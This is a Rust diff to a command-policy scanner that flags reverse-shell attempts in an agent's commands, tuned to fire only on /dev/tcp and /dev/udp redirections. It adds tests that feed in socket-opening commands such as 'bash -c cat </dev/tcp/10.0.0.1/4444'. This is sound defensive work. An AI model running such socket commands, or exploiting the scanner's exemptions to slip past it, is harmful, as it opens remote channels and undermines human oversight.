@@ -7,7 +7,10 @@
 
 use std::borrow::Cow;
 
-use crate::{base_of, commands, is_assignment, is_redirection, Checked, Decision, PolicyReason};
+use crate::{
+    base_of, commands, is_assignment, is_redirection, redirection_body, Checked, Decision,
+    PolicyReason, SHELLS,
+};
 
 /// Concrete finding from scanning argv for agentic containment threats.
 #[derive(Debug, Clone, PartialEq, Eq)]
@@ -44,16 +47,145 @@ pub(crate) fn check_agentic(argv: &[String]) -> Option<Checked> {
     })
 }
 
-fn check_reverse_shell(argv: &[String]) -> Option<AgenticFinding> {
-    // 1. Bash /dev/tcp/ or /dev/udp/ pseudo-device sockets anywhere in argv or inline script.
-    for w in argv {
-        if w.contains("/dev/tcp/") || w.contains("/dev/udp/") {
-            return Some(AgenticFinding {
-                rule_id: "reverse-shell",
-                owasp_ref: "OWASP-ASI05 / ATT&CK-T1059",
-                detail: "raw /dev/tcp or /dev/udp socket redirection".into(),
-            });
+fn mentions_dev_socket(text: &str) -> bool {
+    let text = text.trim_matches(['"', '\'', '\\']);
+    text.contains("/dev/tcp/") || text.contains("/dev/udp/")
+}
+
+/// `Some(Some(target))` when the socket path is in this word.
+/// `Some(None)` when the target is the next word (`>& /dev/tcp/...`).
+/// Heredocs and here-strings are not socket opens.
+fn redirection_socket(word: &str) -> Option<Option<&str>> {
+    let body = redirection_body(word);
+    if body.starts_with("<<") || !(body.starts_with('<') || body.starts_with('>')) {
+        return None;
+    }
+    let target = body.trim_start_matches(['<', '>', '&', '|']);
+    if target.is_empty() {
+        return Some(None);
+    }
+    if target.bytes().all(|b| b.is_ascii_digit()) {
+        return None;
+    }
+    Some(Some(target))
+}
+
+fn shell_c_script(argv: &[String], i: usize) -> bool {
+    let Some(flag) = argv.get(i.wrapping_sub(1)).map(String::as_str) else {
+        return false;
+    };
+    let c_flag = flag == "-c"
+        || flag == "-lc"
+        || (flag.starts_with('-') && !flag.starts_with("--") && flag.contains('c'));
+    c_flag && argv[..i].iter().any(|w| SHELLS.contains(&base_of(w)))
+}
+
+/// A redirection in a shell `-c` script, outside quotes. `<<<` and `<<`
+/// are here-strings and here-documents, not `/dev/tcp` opens.
+fn script_redirects_dev_socket(script: &str) -> bool {
+    let chars: Vec<char> = script.chars().collect();
+    let n = chars.len();
+    let mut i = 0;
+    let mut single = false;
+    let mut double = false;
+    let mut ansi = false;
+    while i < n {
+        let c = chars[i];
+        if ansi {
+            if c == '\\' {
+                i = (i + 2).min(n);
+                continue;
+            }
+            if c == '\'' {
+                ansi = false;
+            }
+            i += 1;
+            continue;
         }
+        if !single && !double && c == '$' && chars.get(i + 1) == Some(&'\'') {
+            ansi = true;
+            i += 2;
+            continue;
+        }
+        if !single && c == '\\' {
+            i = (i + 2).min(n);
+            continue;
+        }
+        if c == '\'' && !double {
+            single = !single;
+            i += 1;
+            continue;
+        }
+        if c == '"' && !single {
+            double = !double;
+            i += 1;
+            continue;
+        }
+        if single || double {
+            i += 1;
+            continue;
+        }
+        if c == '<' && chars.get(i + 1) == Some(&'<') {
+            i += 2;
+            if i < n && chars[i] == '<' {
+                i += 1;
+            }
+            continue;
+        }
+        if c == '<' || c == '>' {
+            i += 1;
+            while i < n && matches!(chars[i], '<' | '>' | '&' | '|') {
+                i += 1;
+            }
+            while i < n && chars[i].is_whitespace() {
+                i += 1;
+            }
+            let start = i;
+            while i < n && !chars[i].is_whitespace() && !matches!(chars[i], ';' | '&' | '|' | ')') {
+                i += 1;
+            }
+            let target: String = chars[start..i].iter().collect();
+            if mentions_dev_socket(&target) {
+                return true;
+            }
+            continue;
+        }
+        i += 1;
+    }
+    false
+}
+
+fn opens_dev_socket(argv: &[String]) -> bool {
+    for (i, word) in argv.iter().enumerate() {
+        if let Some(target) = redirection_socket(word) {
+            let hit = match target {
+                Some(path) => mentions_dev_socket(path),
+                None => argv
+                    .get(i + 1)
+                    .is_some_and(|next| mentions_dev_socket(next)),
+            };
+            if hit {
+                return true;
+            }
+        }
+        if mentions_dev_socket(word) && shell_c_script(argv, i) && script_redirects_dev_socket(word)
+        {
+            return true;
+        }
+    }
+    false
+}
+
+fn check_reverse_shell(argv: &[String]) -> Option<AgenticFinding> {
+    // Bash opens `/dev/tcp` and `/dev/udp` only as redirection targets.
+    // A mention in `echo`, a commit message, `grep`, or a here-document
+    // body is text.
+    if opens_dev_socket(argv) {
+        return Some(AgenticFinding {
+            rule_id: "reverse-shell",
+            owasp_ref: "OWASP-ASI05 / ATT&CK-T1059",
+            detail: "raw /dev/tcp or /dev/udp socket redirection".into(),
+        });
     }
 
     for cmd in commands(argv) {
@@ -430,6 +562,18 @@ mod tests {
             "reverse-shell"
         );
         assert!(scan_agentic(&s(&["nc", "-zv", "localhost", "8761"])).is_none());
+        assert_eq!(
+            scan_agentic(&s(&["bash", "-c", "cat </dev/tcp/10.0.0.1/4444"]))
+                .unwrap()
+                .rule_id,
+            "reverse-shell"
+        );
+        assert!(
+            scan_agentic(&s(&["git", "commit", "-m", "document /dev/tcp/10.0.0.1/9"])).is_none()
+        );
+        assert!(scan_agentic(&s(&["grep", "-n", "/dev/tcp/", "src"])).is_none());
+        assert!(scan_agentic(&s(&["echo", "see /dev/tcp/10.0.0.1/9"])).is_none());
+        assert!(scan_agentic(&s(&["cat", "<<EOF", "prose /dev/udp/10.0.0.1/9", "EOF"])).is_none());
     }
 
     #[test]
